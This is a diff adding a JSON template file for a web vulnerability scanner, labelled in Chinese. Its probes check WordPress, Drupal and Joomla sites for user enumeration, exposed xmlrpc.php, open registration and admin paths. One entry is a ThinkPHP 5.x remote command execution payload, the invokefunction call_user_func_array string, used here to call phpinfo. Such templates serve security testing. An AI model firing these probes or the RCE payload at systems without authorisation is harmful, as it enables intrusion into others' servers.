@@ -1,0 +1,84 @@
+{
+  "templates": [
+    {
+      "name": "WordPress 用户枚举漏洞",
+      "cms": "WordPress",
+      "level": "低危",
+      "request": {
+        "method": "GET",
+        "path": "/wp-json/wp/v2/users",
+        "headers": {}
+      },
+      "match": {
+        "type": "regex",
+        "pattern": "\"id\":\\d+,\"name\":\""
+      },
+      "confidence": 0.85,
+      "detail": "WordPress REST API 用户枚举"
+    },
+    {
+      "name": "WordPress xmlrpc.php 存在",
+      "cms": "WordPress",
+      "level": "信息",
+      "request": {
+        "method": "POST",
+        "path": "/xmlrpc.php",
+        "body": "<?xml version=\"1.0\"?><methodCall><methodName>system.listMethods</methodName></methodCall>",
+        "headers": {
+          "Content-Type": "text/xml"
+        }
+      },
+      "match": {
+        "type": "regex",
+        "pattern": "system.listMethods"
+      },
+      "confidence": 0.9,
+      "detail": "WordPress xmlrpc.php 未禁用"
+    },
+    {
+      "name": "Drupal 用户注册",
+      "cms": "Drupal",
+      "level": "信息",
+      "request": {
+        "method": "GET",
+        "path": "/user/register"
+      },
+      "match": {
+        "type": "regex",
+        "pattern": "Create new account"
+      },
+      "confidence": 0.7,
+      "detail": "Drupal 开放注册"
+    },
+    {
+      "name": "Joomla 管理员目录泄露",
+      "cms": "Joomla",
+      "level": "中危",
+      "request": {
+        "method": "GET",
+        "path": "/administrator/"
+      },
+      "match": {
+        "type": "regex",
+        "pattern": "Joomla! Administration Login"
+      },
+      "confidence": 0.8,
+      "detail": "Joomla 后台管理路径暴露"
+    },
+    {
+      "name": "ThinkPHP 远程命令执行",
+      "cms": "ThinkPHP",
+      "level": "严重",
+      "request": {
+        "method": "GET",
+        "path": "/index.php?s=/index/\\think\\app/invokefunction&function=call_user_func_array&vars[0]=phpinfo&vars[1][]=1"
+      },
+      "match": {
+        "type": "regex",
+        "pattern": "PHP Version"
+      },
+      "confidence": 0.95,
+      "detail": "ThinkPHP 5.x 远程命令执行"
+    }
+  ]
+}
